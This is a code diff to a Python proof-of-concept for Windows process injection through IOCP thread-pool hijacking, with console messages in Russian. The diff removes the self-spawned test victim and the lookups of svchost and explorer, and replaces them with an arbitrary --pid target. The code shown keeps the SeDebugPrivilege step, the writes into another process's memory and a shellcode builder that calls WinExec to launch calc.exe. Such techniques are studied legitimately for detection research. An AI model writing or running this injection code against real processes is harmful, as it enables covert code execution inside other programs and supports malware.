@@ -132,26 +132,6 @@ def ports_of(pid, ti):
     return out
 
 
-def find_process(name):
-    out = subprocess.check_output(["tasklist", "/fo", "csv", "/nh"], text=True,
-                                  encoding="cp866", errors="ignore")
-    for line in out.splitlines():
-        parts = [p.strip('"') for p in line.split('","')]
-        if len(parts) >= 2 and parts[0].lower() == name.lower():
-            return int(parts[1])
-    return None
-
-
-def find_svchost(service):
-    out = subprocess.check_output(["tasklist", "/svc", "/fo", "csv", "/nh"], text=True,
-                                  encoding="cp866", errors="ignore")
-    for line in out.splitlines():
-        parts = [p.strip('"') for p in line.split('","')]
-        if len(parts) >= 3 and parts[0].lower() == "svchost.exe" and service.lower() in parts[2].lower():
-            return int(parts[1])
-    return None
-
-
 def process_alive(pid):
     out = subprocess.run(["tasklist", "/fi", "PID eq %d" % pid], capture_output=True,
                          text=True, encoding="cp866", errors="ignore").stdout
@@ -210,25 +190,6 @@ def wait_for_calc(parent_pid, timeout=6):
     return None, seen
 
 
-def victim_child():
-    WORK_CB = ctypes.CFUNCTYPE(None, ctypes.c_void_p, ctypes.c_void_p, ctypes.c_void_p)
-    k32.CreateThreadpoolWork.argtypes = [WORK_CB, ctypes.c_void_p, ctypes.c_void_p]
-    k32.CreateThreadpoolWork.restype = ctypes.c_void_p
-    k32.SubmitThreadpoolWork.argtypes = [ctypes.c_void_p]
-
-    port = k32.CreateIoCompletionPort(wt.HANDLE(-1), None, 0, 0)
-
-    @WORK_CB
-    def callback(instance, context, work):
-        time.sleep(0.05)
-
-    work = k32.CreateThreadpoolWork(callback, None, None)
-    for _ in range(4):
-        k32.SubmitThreadpoolWork(work)
-    print("READY %d" % os.getpid(), flush=True)
-    time.sleep(120)
-
-
 def build_shellcode(winexec_addr, cmd_addr):
     # mov rax, WinExec; mov rcx, cmd; mov edx, 1; sub rsp, 0x28;
     # call rax; add rsp, 0x28; ret
@@ -243,43 +204,14 @@ def build_shellcode(winexec_addr, cmd_addr):
 
 def main():
     ap = argparse.ArgumentParser(description="Демонстрация исполнения кода через IOCP")
-    ap.add_argument("--target", choices=["victim", "svchost", "explorer"], default="victim",
-                    help="victim — тестовая жертва в текущей сессии; svchost — служба Schedule; "
-                         "explorer — пользовательская сессия")
-    ap.add_argument("--victim-child", action="store_true", help=argparse.SUPPRESS)
+    ap.add_argument("--pid", type=int, required=True, help="PID целевого процесса")
     args = ap.parse_args()
 
-    if args.victim_child:
-        victim_child()
-        return
-
+    pid = args.pid
     print("=== Демонстрация: исполнение кода через IOCP ===")
     print("Только изолированная ВМ. Скрипт открывает чужой процесс и пишет в память.\n")
-
-    child = None
-    if args.target == "victim":
-        child = subprocess.Popen([sys.executable, os.path.abspath(__file__), "--victim-child"],
-                                 stdout=subprocess.PIPE, text=True, encoding="utf-8", bufsize=1)
-        line = child.stdout.readline().strip()
-        if not line.startswith("READY "):
-            print("Не удалось запустить жертву:", line)
-            return
-        pid = int(line.split()[1])
-        target_name = "python.exe (тестовая жертва с IOCP)"
-    elif args.target == "svchost":
-        pid = find_svchost("Schedule")
-        target_name = "svchost.exe (служба Schedule)"
-    else:
-        pid = find_process("explorer.exe")
-        target_name = "explorer.exe"
-
-    if not pid:
-        print("Цель не найдена.")
-        return
-
-    print("Цель: %s, PID %d" % (target_name, pid))
-    if args.target != "victim":
-        print("SeDebugPrivilege:", "OK" if enable_debug_privilege() else "не включилась, пробуем без неё")
+    print("Цель: PID %d" % pid)
+    print("SeDebugPrivilege:", "OK" if enable_debug_privilege() else "не включилась, пробуем без неё")
 
     ti = type_index_of_own_port()
     ports = ports_of(pid, ti)
@@ -334,7 +266,7 @@ def main():
 
     print()
     if found:
-        print("calc.exe PID %d, родитель PID %d (%s)" % (found["pid"], found["ppid"], target_name))
+        print("calc.exe PID %d, родитель PID %d (цель PID %d)" % (found["pid"], found["ppid"], pid))
         print("РЕЗУЛЬТАТ: УСПЕХ — calc.exe создан процессом-целью.")
         print("Это значит, что код исполнился в пуле потоков цели, а не в инъекторе.")
     else:
@@ -346,9 +278,6 @@ def main():
         print("РЕЗУЛЬТАТ: НЕ УСПЕХ.")
         print("Проверьте: права администратора, SeDebugPrivilege, базу kernel32/ASLR, "
               "что цель — x64 и у неё есть IOCP.")
-
-    if child is not None:
-        print("\nЖертва и calc оставлены для проверки; закройте их вручную.")
 
 
 if __name__ == "__main__":
